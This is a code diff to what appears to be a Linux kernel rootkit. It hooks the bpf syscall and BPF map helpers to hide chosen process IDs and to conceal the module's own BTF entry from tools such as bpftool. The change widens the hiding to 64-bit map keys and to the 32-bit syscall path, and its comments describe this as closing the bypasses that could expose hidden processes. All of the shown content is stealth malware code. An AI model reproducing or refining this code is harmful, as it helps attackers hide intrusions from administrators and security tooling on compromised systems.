@@ -472,7 +472,7 @@ static notrace void *hook_bpf_map_lookup_elem(struct bpf_map *map, const void *k
     if (!orig_bpf_map_lookup_elem) return NULL;
     if (is_obf_config_map(map)) return orig_bpf_map_lookup_elem(map, key);
     ret = orig_bpf_map_lookup_elem(map, key);
-    if (ret && map && key && map->key_size == sizeof(u32)) {
+    if (ret && map && key && map->key_size >= sizeof(u32)) {
         v = *(const u32 *)key;
         if (v > 0 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v))
             return NULL;
@@ -489,7 +489,7 @@ static notrace long hook_bpf_map_update_elem(struct bpf_map *map, void *key,
     u32 v;
     if (!orig_bpf_map_update_elem) return -ENOSYS;
     if (is_obf_config_map(map)) return orig_bpf_map_update_elem(map, key, value, flags);
-    if (map && key && map->key_size == sizeof(u32)) {
+    if (map && key && map->key_size >= sizeof(u32)) {
         v = *(const u32 *)key;
         if (v > 0 && v < PID_MAX_VALUE && should_hide_any_pid_by_int((int)v))
             return 0;
@@ -942,35 +942,24 @@ static notrace u32 hook_bpf_prog_run_fn(u64 *regs, const struct bpf_insn *insn)
 static asmlinkage long (*orig_bpf)(const struct pt_regs *);
 static asmlinkage long (*orig_bpf_ia32)(const struct pt_regs *);
 
-static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
+/* Shared raw-bpf syscall filter for x64 (cmd=di, attr=si) and ia32
+ * (cmd=bx, attr=cx). Reads the first 4 bytes of the map key directly from
+ * the user attribute so a hidden PID key cannot be stashed even when the
+ * map key is u64 (low 32 bits on little-endian) and filters BTF idr walks.
+ * No fd resolution: the raw syscall path is the bypass we are closing. */
+static notrace long bpf_syscall_dispatch(const struct pt_regs *regs,
+                                         int cmd,
+                                         union bpf_attr __user *uattr,
+                                         asmlinkage long (*orig_fn)(const struct pt_regs *))
 {
-    int cmd;
-    union bpf_attr __user *uattr;
     u32 id, hidden;
     long rc;
 
-    if (!orig_bpf) return -ENOSYS;
+    if (!orig_fn) return -ENOSYS;
 
-    /* v8.9 (C29): a hidden pid must not be stashed in a bpf map key.
-     * The helper hooks (bpf_map_lookup_elem/update) only see calls made
-     * from BPF programs; the raw syscall path goes straight to
-     * map->ops->map_lookup_elem and bypasses them. Intercept the
-     * syscall commands here and read the first 4 bytes of the user
-     * key directly: a hidden pid (or hidden child/thread) key gets
-     * lookup -ENOENT / update silent no-op. No fd resolution — the
-     * syscall-path map fd can fail to resolve under fdget and the
-     * false-positive surface (an unrelated u32 key equal to a hidden
-     * pid) is far smaller than the leak it closes. */
-    cmd = (int)regs->di;
-    uattr = (union bpf_attr __user *)(unsigned long)regs->si;
     if ((cmd == BPF_MAP_LOOKUP_ELEM || cmd == BPF_MAP_UPDATE_ELEM) && uattr) {
         u64 key_ptr = 0;
         u32 kv = 0;
-        /* Diagnosed 2026-12-19 (810091e probe, run 50529139885): the
-         * chain fires and reads cleanly on every kernel; the 5.4-6.1
-         * "leak" was the C29 test itself passing freed ctypes buffers
-         * (kv 0 on 5.4-6.1, stale-but-intact on 6.8/6.12). Test fixed;
-         * probes removed. */
         int g1 = get_user(key_ptr, &uattr->key);
         int g2 = g1 ? -1 : get_user(kv, (u32 __user *)(unsigned long)key_ptr);
         bool hide = (!g1 && !g2 && kv > 0 && kv < PID_MAX_VALUE)
@@ -979,41 +968,38 @@ static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
             return cmd == BPF_MAP_LOOKUP_ELEM ? -ENOENT : 0;
     }
 
-    /* v8.9 (F7): filter BTF enumeration commands so bpftool btf list
-     * does not expose our module's BTF object via the idr walk. */
     hidden = READ_ONCE(nch_hidden_btf_id);
     if (hidden) {
-        cmd   = (int)regs->di;
-        uattr = (union bpf_attr __user *)(unsigned long)regs->si;
-
-        /* BPF_BTF_GET_FD_BY_ID: block direct fd lookup for hidden id */
         if (cmd == BPF_BTF_GET_FD_BY_ID && uattr) {
             if (!get_user(id, &uattr->btf_id) && id == hidden)
                 return -ENOENT;
         }
-
-        /* BPF_BTF_GET_NEXT_ID: skip over hidden id in the idr walk.
-         * Let orig run; if it hands back our id, forward start_id
-         * past it and re-invoke so userspace never sees the entry. */
         if (cmd == BPF_BTF_GET_NEXT_ID && uattr) {
-            rc = orig_bpf(regs);
+            rc = orig_fn(regs);
             if (rc == 0 && !get_user(id, &uattr->next_id) &&
                 id == hidden) {
-                /* Advance start_id beyond the hidden entry */
                 if (!put_user(id, &uattr->start_id))
-                    rc = orig_bpf(regs);
+                    rc = orig_fn(regs);
             }
             return rc;
         }
     }
 
-    return orig_bpf(regs);
+    return orig_fn(regs);
+}
+
+static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
+{
+    return bpf_syscall_dispatch(regs, (int)regs->di,
+                                (union bpf_attr __user *)(unsigned long)regs->si,
+                                orig_bpf);
 }
 
 static notrace asmlinkage long hook_bpf_ia32(const struct pt_regs *regs)
 {
-    if (!orig_bpf_ia32) return -ENOSYS;
-    return orig_bpf_ia32(regs);
+    return bpf_syscall_dispatch(regs, (int)regs->bx,
+                                (union bpf_attr __user *)(unsigned long)regs->cx,
+                                orig_bpf_ia32);
 }
 
 
